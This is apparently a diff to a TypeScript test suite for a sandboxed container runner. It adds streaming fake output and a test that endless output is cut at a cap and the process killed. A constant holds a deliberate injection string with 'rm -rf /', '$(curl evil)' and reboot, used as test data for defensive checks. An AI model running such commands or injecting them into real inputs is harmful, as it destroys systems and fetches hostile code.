@@ -22,14 +22,36 @@ const testEnv = env as AgentsEnv;
 /** A script that would do damage if it ever reached a command line. */
 const HOSTILE = `echo "$(id)"; '; rm -rf / #\n$(curl evil) \`reboot\``;
 
-const bytes = (s: string): ArrayBuffer => new TextEncoder().encode(s).buffer as ArrayBuffer;
+/** A stream of `s` in chunks of 4 KiB, then closed. */
+function streamOf(s: string): ReadableStream<Uint8Array> {
+  const all = new TextEncoder().encode(s);
+  let at = 0;
+  return new ReadableStream({
+    pull(c) {
+      if (at >= all.byteLength) c.close();
+      else c.enqueue(all.slice(at, (at += 4096)));
+    },
+  });
+}
+
+/** A stream that never ends: a background process writing to the pipe forever. */
+function endless(onPull: () => void): ReadableStream<Uint8Array> {
+  return new ReadableStream({
+    pull(c) {
+      onPull();
+      c.enqueue(new Uint8Array(4096).fill(0x61));
+    },
+  });
+}
+
+const never = () => new ReadableStream<Uint8Array>();
 
 interface FakeOptions {
   running?: boolean;
   images?: Record<string, string>;
   /** Readiness probes that fail before one succeeds. */
   notReady?: number;
-  output?: { stdout?: string; stderr?: string; exitCode: number } | 'hang' | 'throw';
+  output?: { stdout?: string; stderr?: string; exitCode: number } | 'hang' | 'endless' | 'throw';
 }
 
 function fakeContainer(o: FakeOptions = {}) {
@@ -38,6 +60,8 @@ function fakeContainer(o: FakeOptions = {}) {
     exec: [] as { cmd: string[]; options: ContainerExecOptions | undefined }[],
     destroyed: 0,
     killed: 0,
+    /** Chunks the endless stream produced. */
+    pulled: 0,
     written: [] as { path: string; content: unknown }[],
   };
   let probes = 0;
@@ -56,19 +80,26 @@ function fakeContainer(o: FakeOptions = {}) {
       }
       const out = o.output ?? { stdout: 'ok\n', exitCode: 0 };
       if (out === 'throw') throw new Error(`platform error quoting ${HOSTILE}`);
+      let killed: (code: number) => void = () => undefined;
+      const exitCode =
+        out === 'hang' || out === 'endless'
+          ? new Promise<number>((resolve) => {
+              killed = resolve;
+            })
+          : Promise.resolve(out.exitCode);
       return {
-        exitCode: Promise.resolve(0),
-        kill: () => {
+        exitCode,
+        kill: (signal?: number) => {
           calls.killed += 1;
+          killed(128 + (signal ?? 15));
         },
-        output: () =>
+        stdout:
           out === 'hang'
-            ? new Promise<never>(() => undefined)
-            : Promise.resolve({
-                stdout: bytes(out.stdout ?? ''),
-                stderr: bytes(out.stderr ?? ''),
-                exitCode: out.exitCode,
-              }),
+            ? never()
+            : out === 'endless'
+              ? endless(() => (calls.pulled += 1))
+              : streamOf(out.stdout ?? ''),
+        stderr: typeof out === 'string' ? never() : streamOf(out.stderr ?? ''),
       } as unknown as ExecProcess;
     },
     async destroy() {
@@ -106,7 +137,9 @@ describe('sandbox caps (#161 item 6)', () => {
   it('run the script from a fixed command with the timeout and output caps', () => {
     expect(SANDBOX_COMMAND.slice(0, 2)).toEqual(['/bin/bash', '-c']);
     const body = SANDBOX_COMMAND[2] ?? '';
-    expect(body).toContain('timeout --kill-after=5 60 /bin/bash /workspace/run.sh </dev/null');
+    expect(body).toContain(
+      'timeout --kill-after=5 60 setpriv --reuid=10001 --regid=10001 --clear-groups /bin/bash /workspace/run.sh </dev/null',
+    );
     expect(body).toContain(`head -c ${SANDBOX_OUTPUT_BYTES + 1} /tmp/run.out`);
     expect(body).toContain(`head -c ${SANDBOX_OUTPUT_BYTES + 1} /tmp/run.err >&2`);
   });
@@ -193,6 +226,20 @@ describe('runInContainer', () => {
     expect(r.truncated).toBe(true);
     expect(r.exitCode).toBe(3);
     expect(r.timedOut).toBe(false);
+  });
+
+  it('cuts an endless stream at the cap, kills the process and destroys the container', async () => {
+    const { container, files, calls } = fakeContainer({ output: 'endless' });
+    const r = await runInContainer(container, files, 'true', deps);
+    expect(r.stdout).toHaveLength(SANDBOX_OUTPUT_BYTES);
+    expect(r.stderr).toBe('');
+    expect(r.truncated).toBe(true);
+    expect(r.exitCode).toBe(137);
+    expect(r.timedOut).toBe(false);
+    expect(calls.killed).toBe(1);
+    // Reading stopped at the cap: at most one chunk past it, plus the stream's own read-ahead.
+    expect(calls.pulled).toBeLessThanOrEqual(SANDBOX_OUTPUT_BYTES / 4096 + 2);
+    expect(calls.destroyed).toBe(1);
   });
 
   it('reports a timeout from exit status 124, and 137 only once the time is up', async () => {
